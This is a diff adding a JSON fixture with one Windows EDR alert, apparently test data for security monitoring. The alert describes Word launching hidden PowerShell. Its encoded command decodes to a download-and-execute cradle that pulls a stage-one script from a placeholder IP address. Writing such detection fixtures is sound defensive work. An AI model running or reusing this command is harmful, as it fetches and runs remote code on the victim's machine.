@@ -1,0 +1,22 @@
+[
+  {
+    "event_id": "qa-evt-001",
+    "timestamp": "2026-12-27T01:45:00Z",
+    "source": "edr-windows",
+    "host": "QA-WKS-09",
+    "user": "corp\\qa.analyst",
+    "severity": "high",
+    "process": {
+      "name": "powershell.exe",
+      "parent_name": "winword.exe",
+      "command_line": "powershell.exe -NoP -NonI -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADcANwAvAHMAdABhAGcAZQAxAC4AcABzADEAJwApAA=="
+    },
+    "network": {
+      "source_ip": "10.30.1.15",
+      "destination_ip": "198.51.100.77",
+      "destination_port": 80,
+      "protocol": "tcp"
+    },
+    "message": "Word spawned hidden encoded PowerShell contacting 198.51.100.77"
+  }
+]
